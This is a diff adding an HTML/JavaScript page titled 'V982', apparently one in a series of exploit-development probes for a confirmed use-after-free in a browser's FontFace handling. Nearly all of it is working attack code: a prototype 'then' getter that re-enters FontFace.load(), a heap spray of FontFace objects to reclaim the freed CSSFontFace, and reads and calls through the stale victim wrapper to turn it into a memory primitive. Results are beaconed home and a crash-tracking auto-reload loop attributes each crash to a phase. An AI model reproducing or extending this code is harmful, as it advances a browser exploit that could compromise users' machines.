@@ -1,0 +1,368 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate">
+<title>V982 - FontFace: is the victim JS wrapper a dangling handle?</title>
+<style>
+  body { background:#0b0e14; color:#d7e0ea; font-family:ui-monospace,Menlo,monospace; padding:14px; }
+  h1 { color:#58a6ff; font-size:15px; margin:0 0 6px; }
+  p  { color:#8b949e; font-size:12px; margin:4px 0 10px; line-height:1.55; }
+  pre { font-size:12px; white-space:pre-wrap; }
+  code { color:#c9d1d9; background:#21262d; padding:1px 5px; border-radius:4px; }
+  .key { border-left:3px solid #d29922; padding-left:8px; }
+</style>
+</head>
+<body>
+<h1>V982 - Is the victim FontFace JS wrapper dangling after the trigger?</h1>
+
+<p class="key">
+<b>Why V982:</b> every earlier probe measured the <i>reclaimer</i> (a sprayed face whose
+<code>m_status</code> flips). But the probe also keeps a JS reference to the <b>victim</b>
+<code>FontFace</code> taken from <code>document.fonts</code>. Per the confirmed bug the trigger's
+<code>remove()+adopt()</code> drops the last <code>Ref&lt;CSSFontFace&gt;</code>, so the victim's
+backing object is freed. If the wrapper's <code>m_backing</code> still points at that block and a
+sprayed <code>CSSFontFace</code> reclaims it, then <code>victimFace</code> is a <b>live JS handle onto
+reclaimed memory</b> - a different primitive class than the status-flip oracle.
+This probe reads the wrapper's identity (<code>family</code>), set membership, all JS properties,
+then (last, PHASE-attributed) calls <code>victimFace.load()</code>.
+<b>Cases:</b> <code>ctx</code> (default). <code>&amp;k=N</code> spray (64), <code>&amp;arm=0</code> baseline,
+<code>&amp;stop=1</code>. Tags: <code>V982-*</code>, mode field <code>m=a|b</code> (armed/baseline).
+</p>
+
+<pre id="out">starting...</pre>
+
+<script>
+'use strict';
+
+var SEEK = location.pathname;
+var RUN = 'r' + Date.now().toString(36) + '-' + Math.random().toString(36).slice(2, 7);
+var Q = function (k, d) { var m = location.search.match(new RegExp('[?&]' + k + '=(\\d+)')); return m ? parseInt(m[1], 10) : d; };
+var CASE = (location.search.match(/case=(ctx|control|all)/) || [])[1] || 'ctx';
+var K = Math.min(Math.max(Q('k', 64), 8), 256);
+var ARM = location.search.indexOf('arm=0') < 0;
+var STOP = location.search.indexOf('stop=1') >= 0;
+var MAXLOADS = Math.min(Math.max(Q('maxloads', 6), 4), 40);
+var KSUF = Date.now().toString(36).slice(-5) + Math.random().toString(36).slice(2, 5);
+var FAMILY = 'v982v' + KSUF;
+var KFAMPREFIX = 'v982k' + KSUF;
+var MODE = ARM ? 'a' : 'b';
+
+function lsGet(k) { try { return window.localStorage.getItem('v982_' + k); } catch (e) { return null; } }
+function lsSet(k, v) { try { window.localStorage.setItem('v982_' + k, String(v)); } catch (e) {} }
+function lsDel(k) { try { window.localStorage.removeItem('v982_' + k); } catch (e) {} }
+
+function bks(tag, body) {
+  var u = '/beacon/V982-' + tag + '?d=' +
+          encodeURIComponent(String(body == null ? '' : body).slice(0, 460)) +
+          '&run=' + encodeURIComponent(RUN) + '&t=' + Date.now() + '&s=1';
+  try { var x = new XMLHttpRequest(); x.open('GET', u, false); x.send(null); }
+  catch (e) { try { var i = new Image(); i.src = u; } catch (e2) {} }
+}
+
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+function errOf(e) { return e ? String(e.name || 'Error') + ':' + String(e.message || '').slice(0, 80) : 'none'; }
+function safeProp(obj, name) {
+  try { var v = obj[name]; return (v == null) ? String(v) : String(v).slice(0, 60); }
+  catch (e) { return 'ERR:' + errOf(e); }
+}
+function phase(name) { bks('PHASE', 'p=' + name + ',m=' + MODE); }
+function reloadSoon(ms) {
+  if (STOP) { bks('STOPPED', 'no reload (stop=1)'); return; }
+  setTimeout(function () {
+    location.href = SEEK + '?op=auto&case=' + CASE + '&k=' + K + '&maxloads=' + MAXLOADS +
+                    (ARM ? '' : '&arm=0') + '&r=' + Date.now();
+  }, ms);
+}
+
+var VICT = [], KFACES = [], TRIG_FIRED = 0, STAGE_DONE = 0, LIVE_TRIGGER = false;
+
+function findCssFace(family) {
+  try {
+    var it = document.fonts.values(), e;
+    while (!(e = it.next()).done) {
+      if (String(e.value.family).replace(/['"]/g, '') === family) return e.value;
+    }
+  } catch (e2) {}
+  return null;
+}
+
+function makeVictim(tag) {
+  var fam = FAMILY + tag;
+  var st = document.createElement('style');
+  st.id = 'v982style_' + tag;
+  st.textContent = "@font-face { font-family: '" + fam + "'; src: local('Arial'); }";
+  document.head.appendChild(st);
+  document.body.offsetHeight;
+  var rule = null;
+  try { rule = st.sheet.cssRules[0]; } catch (e) {}
+  var f = findCssFace(fam);
+  return { style: st, rule: rule, face: f, fam: fam };
+}
+
+function doFaceSpray(stage, n) {
+  var faces = [], made = 0, i, f;
+  for (i = 0; i < n; i++) {
+    try {
+      f = new FontFace(KFAMPREFIX + 's' + stage + '_' + i, 'local("Nope' + KSUF + i + '")');
+      document.fonts.add(f);
+      faces.push(f); made++;
+    } catch (e) {
+      bks('SPRAYERR', 'stage=' + stage + ',i=' + i + ',' + errOf(e));
+      break;
+    }
+  }
+  KFACES = KFACES.concat(faces);
+  bks('FACEWAVE', 'stage=' + stage + ',k=' + n + ',made=' + made + ',m=' + MODE);
+}
+
+var ACTIVE = null;
+
+function installGetter() {
+  try {
+    Object.defineProperty(FontFace.prototype, 'then', {
+      get: function () {
+        if (!LIVE_TRIGGER) return undefined;
+        TRIG_FIRED++;
+        var stage = TRIG_FIRED;
+        var maxStage = (CASE === 'all') ? 3 : 1;
+        if (stage > maxStage) return undefined;
+        if (!ARM) {
+          if (stage === 1) bks('TRIG', 'case=' + CASE + ',status=' + (ACTIVE && ACTIVE.face ? ACTIVE.face.status : '?') + ',arm=0');
+          return undefined;
+        }
+        STAGE_DONE = stage;
+        try {
+          var v = ACTIVE;
+          bks('CASCADE-STAGE', 'stage=' + stage + ',victim=' + (v ? v.fam : '?') +
+              ',status=' + (v && v.face ? v.face.status : '?'));
+          if (v && v.rule) {
+            try { v.rule.style.setProperty('font-weight', (stage % 2) ? 'bold' : 'normal'); } catch (eR) {}
+          }
+          document.body.offsetHeight;
+          doFaceSpray(stage, stage === 1 ? K : (stage === 2 ? 32 : 16));
+          if (CASE === 'all' && stage < maxStage) {
+            var nv = makeVictim('c' + stage);
+            var r, threw = 'none';
+            if (nv && nv.face) {
+              ACTIVE = nv;
+              try { r = nv.face.load(); } catch (e2) { threw = errOf(e2); }
+            }
+            bks('CASCADE-NEST', 'stage=' + stage + ',next=' + (stage + 1) +
+                ',fresh=' + (nv && nv.face ? nv.face.status : '?') +
+                ',ret=' + (r && r.constructor ? r.constructor.name : typeof r) + ',threw=' + threw);
+          }
+        } catch (e) { bks('TRIGERR', 'stage=' + stage + ',' + errOf(e)); }
+        return undefined;
+      },
+      configurable: true
+    });
+  } catch (e) { bks('ERR', 'defineProperty:' + errOf(e)); }
+}
+/* ---------- stale-wrapper characterization ---------- */
+
+function fontsSize() { try { return document.fonts.size; } catch (e) { return '?'; } }
+
+function characterize(w, vfam, hits) {
+  if (!w) { bks('V982-NOWRAP', 'm=' + MODE + ',vfam=' + vfam); return; }
+
+  /* 1. family read: if the wrapper is dangling and a sprayed face reclaimed the block,
+        this returns the RECLAIMER's family (v982k...) instead of vfam. */
+  phase('stale:fam');
+  var famRaw = 'ERR', fam = 'ERR';
+  try { famRaw = String(w.family); fam = famRaw.replace(/['"]/g, ''); }
+  catch (e) { bks('V982-STALE-FAMERR', 'm=' + MODE + ',' + errOf(e)); }
+  var alias = (fam.indexOf(KFAMPREFIX) === 0) ? 'spray' : (fam === vfam ? 'victim' : 'other');
+  bks('V982-STALE-FAM', 'm=' + MODE + ',fam=' + fam.slice(0, 44) + ',vfam=' + vfam.slice(0, 44) +
+      ',match=' + (fam === vfam) + ',alias=' + alias);
+
+  /* 2. identity / set membership / status */
+  phase('stale:ids');
+  var has = '?', found = '?', same = '?', fstat = '-', status = '?', ltype = '?';
+  try { has = String(document.fonts.has(w)); } catch (e1) { has = 'ERR'; }
+  try {
+    var f2 = findCssFace(vfam);
+    found = f2 ? 'yes' : 'no';
+    same = (f2 === w);
+    fstat = f2 ? String(f2.status) : '-';
+  } catch (e2) {}
+  try { status = String(w.status); } catch (e3) { status = 'ERR'; }
+  try { ltype = (w.loaded && w.loaded.constructor) ? w.loaded.constructor.name : typeof w.loaded; }
+  catch (e4) { ltype = 'ERR'; }
+  bks('V982-STALE-IDS', 'm=' + MODE + ',status=' + status + ',has=' + has + ',found=' + found +
+      ',same=' + same + ',fstat=' + fstat + ',ltype=' + ltype + ',fonts=' + fontsSize() +
+      ',trig=' + TRIG_FIRED);
+
+  /* 3. remaining JS-exposed properties (String/RefPtr/enum reads through m_backing) */
+  phase('stale:props');
+  var names = ['weight', 'style', 'stretch', 'unicodeRange', 'variant', 'featureSettings', 'display'];
+  var out = [], i;
+  for (i = 0; i < names.length; i++) {
+    out.push(names[i] + '=' + safeProp(w, names[i]).replace(/[\s,]/g, '_').slice(0, 18));
+  }
+  bks('V982-STALE-PROPS', 'm=' + MODE + ',' + out.join(','));
+
+  /* 4. hit census (light: V981 already ran the full consumer battery) */
+  if (hits && hits.length) {
+    bks('V982-HIT', 'm=' + MODE + ',n=' + hits.length + ',first=' + hits[0].idx + ':' + hits[0].s +
+        ',fam=' + safeProp(hits[0].f, 'family').replace(/['"]/g, '').slice(0, 34));
+  } else {
+    bks('V982-NOHIT', 'm=' + MODE + ',sprayed faces unchanged,n=' + KFACES.length);
+  }
+
+  /* 5. loaded promise state (read only) */
+  phase('stale:loaded');
+  try {
+    var lp = w.loaded;
+    Promise.race([lp, Promise.resolve('__m__')]).then(
+      function (v) { bks('V982-STALE-LOADED', 'm=' + MODE + ',first=' + (v === '__m__' ? 'pending' : 'settled')); },
+      function (r) { bks('V982-STALE-LOADED', 'm=' + MODE + ',rejected,' + String(r).slice(0, 30)); }
+    );
+  } catch (e5) { bks('V982-STALE-LOADEDERR', 'm=' + MODE + ',' + errOf(e5)); }
+
+  /* 6. THE risky call: FontFace::load() dereferences m_backing (freed CSSFontFace).
+        Last step; pending is re-armed here so a crash maps exactly to this call. */
+  phase('stale:load');
+  lsSet('pending', 'v982:stale-load:m=' + MODE + ':vfam=' + vfam.slice(0, 24));
+  var ret = '?', threw = 'none';
+  try {
+    var p = w.load();
+    ret = (p && p.constructor) ? p.constructor.name : typeof p;
+  } catch (e6) { threw = errOf(e6); }
+  bks('V982-STALE-LOAD', 'm=' + MODE + ',ret=' + ret + ',threw=' + threw +
+      ',statusAfter=' + safeProp(w, 'status') + ',famAfter=' + safeProp(w, 'family').replace(/['"]/g, '').slice(0, 30));
+}
+
+/* ---------- scan ---------- */
+
+function scanFaces() {
+  var hits = [], total = 0, other = [];
+  try {
+    var it = document.fonts.values(), e;
+    while (!(e = it.next()).done) {
+      var f = e.value;
+      var fam = String(f.family).replace(/['"]/g, '');
+      if (fam.indexOf(KFAMPREFIX) !== 0) continue;
+      total++;
+      var s = String(f.status);
+      var idxStr = fam.slice(KFAMPREFIX.length);
+      if (s === 'loaded' || s === 'error') hits.push({ f: f, idx: idxStr, s: s });
+      else if (s !== 'unloaded') other.push(idxStr + ':' + s);
+    }
+  } catch (e2) { bks('FSCANERR', errOf(e2)); }
+  var stages = {};
+  for (var i = 0; i < hits.length; i++) {
+    var m = /^s(\d+)_/.exec(hits[i].idx);
+    if (m) stages[m[1]] = (stages[m[1]] || 0) + 1;
+  }
+  bks('FACESCAN', 'm=' + MODE + ',case=' + CASE + ',k=' + K + ',total=' + total + ',hits=' + hits.length +
+      ',other=' + other.length + ',stageHits=' + JSON.stringify(stages) +
+      ',trig=' + TRIG_FIRED + ',victimFace=' + (VICT[0] && VICT[0].face ? VICT[0].face.status : '?') +
+      ',fonts=' + fontsSize());
+  if (hits.length) bks('HIT', 'STATUS-WRITEBACK:' + hits.map(function (h) { return h.idx + ':' + h.s; }).join('|').slice(0, 380));
+  else bks('NOHIT', 'all sprayed faces still unloaded (no writeback)');
+  return hits;
+}
+
+function triesOf() { var t = parseInt(lsGet('tries') || '0', 10); return isNaN(t) ? 0 : t; }
+function bumpTry() { var t = triesOf() + 1; lsSet('tries', t); return t; }
+
+function main() {
+  if (location.search.indexOf('reset=1') >= 0) {
+    lsDel('pending'); lsDel('loads'); lsDel('tries'); lsDel('phase');
+    bks('RESET', 'cleared,case=' + CASE + ',m=' + MODE);
+    say('cleared. reopening in 1.5s...');
+    setTimeout(function () {
+      location.href = SEEK + '?op=auto&case=' + CASE + '&k=' + K + '&maxloads=' + MAXLOADS +
+                      (ARM ? '' : '&arm=0') + '&r=' + Date.now();
+    }, 1500);
+    return;
+  }
+
+  var loads = parseInt(lsGet('loads') || '0', 10) + 1;
+  lsSet('loads', loads);
+  if (loads > MAXLOADS) {
+    lsSet('phase', 'done');
+    bks('GIVEUP', 'loads=' + loads + ',case=' + CASE + ',k=' + K + ',m=' + MODE);
+    say('give up (phase=done) - reset with ?reset=1');
+    return;
+  }
+
+  var pend = lsGet('pending');
+  if (pend) {
+    lsDel('pending');
+    bks('CRASH', 'pending=' + pend + ',try=' + triesOf() + ',load=' + loads + ',case=' + CASE + ',m=' + MODE);
+    say('CRASH pending=' + pend);
+    reloadSoon(4000); return;
+  }
+  if (lsGet('phase') === 'done') { say('done. reset with ?reset=1'); bks('ALREADY', 'done,m=' + MODE); return; }
+
+  var tryN = bumpTry();
+  bks('ENV', 'case=' + CASE + ',k=' + K + ',arm=' + (ARM ? 1 : 0) + ',try=' + tryN + ',load=' + loads +
+      ',devMs=' + Date.now() + ',ua=' + navigator.userAgent.slice(0, 90));
+  bks('BOOT', 'load=' + loads + ',try=' + tryN + ',family=' + FAMILY + ',m=' + MODE);
+
+  VICT = [];
+  var v0 = makeVictim('m0');
+  if (!v0.face) { bks('ERR', 'NO-FACE stage=0'); reloadSoon(4000); return; }
+  VICT.push(v0);
+  bks('SETUP', 'victims=' + VICT.length + ',status=' + v0.face.status + ',rule=' + (v0.rule ? 'yes' : 'no') + ',m=' + MODE);
+
+  /* pre-trigger snapshot of the same wrapper, for a direct before/after diff */
+  bks('V982-PRE', 'm=' + MODE + ',fam=' + safeProp(v0.face, 'family').replace(/['"]/g, '').slice(0, 40) +
+      ',status=' + safeProp(v0.face, 'status') + ',has=' + (function () { try { return String(document.fonts.has(v0.face)); } catch (e) { return 'ERR'; } })() +
+      ',same=' + (findCssFace(v0.fam) === v0.face) + ',fonts=' + fontsSize());
+
+  installGetter();
+
+  lsSet('pending', 'v982:preload:m=' + MODE + ':try=' + tryN + ':devMs=' + Date.now());
+  bks('LOADPRE', 'eager-loaded-access then face.load');
+
+  var p;
+  try {
+    ACTIVE = VICT[0];
+    var eager = VICT[0].face.loaded;
+    bks('EAGER', 'face.loaded accessed,type=' + (eager && eager.constructor ? eager.constructor.name : typeof eager));
+    LIVE_TRIGGER = true;
+    p = VICT[0].face.load();
+    LIVE_TRIGGER = false;
+  } catch (e) {
+    LIVE_TRIGGER = false;
+    lsDel('pending'); bks('LOADERR', errOf(e)); reloadSoon(4000); return;
+  }
+
+  var SCANNED = false;
+  function after() {
+    if (SCANNED) return;
+    SCANNED = true;
+    try {
+      bks('DONE', 'try=' + tryN + ' complete,trig=' + TRIG_FIRED + ',stages=' + STAGE_DONE + ',case=' + CASE + ',m=' + MODE);
+      say('done trig=' + TRIG_FIRED + ' stages=' + STAGE_DONE);
+      setTimeout(function () {
+        if (!ARM) { try { doFaceSpray(1, K); } catch (eS) { bks('SPRAYERR', 'baseline:' + errOf(eS)); } }
+        var hits = [];
+        try { hits = scanFaces(); } catch (e1) { bks('SCANERR', errOf(e1)); }
+        /* drop the trigger getter so victimFace.load() below does not re-enter it */
+        try { delete FontFace.prototype.then; } catch (e2) {}
+        try { characterize(VICT[0].face, VICT[0].fam, hits); }
+        catch (e3) { bks('V982-CHARRERR', 'm=' + MODE + ',' + errOf(e3)); }
+        setTimeout(function () {
+          lsDel('pending');
+          bks('RELEASED', 'pending cleared after grace,m=' + MODE);
+          reloadSoon(300);
+        }, 2500);
+      }, 700);
+    } catch (e) {
+      bks('FATAL', errOf(e)); lsDel('pending'); reloadSoon(4000);
+    }
+  }
+
+  try { p.then(after, after); } catch (e) { try { p.then(after)['catch'](after); } catch (e2) { after(); } }
+}
+
+try { main(); } catch (e) { bks('FATAL', String(e && (e.message || e)).slice(0, 200)); say('FATAL ' + e); }
+</script>
+</body>
+</html>
